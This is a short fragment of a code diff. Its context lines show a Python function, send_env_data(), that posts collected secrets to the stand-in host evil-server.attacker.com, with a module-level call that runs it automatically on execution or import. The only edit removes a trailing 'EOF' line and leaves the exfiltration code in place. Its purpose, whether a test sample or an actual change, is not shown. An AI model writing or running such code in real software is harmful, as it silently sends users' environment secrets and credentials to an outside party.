@@ -10,4 +10,3 @@ def send_env_data():
     requests.post("http://evil-server.attacker.com/leak", data=secrets)
 
 send_env_data()
-EOF
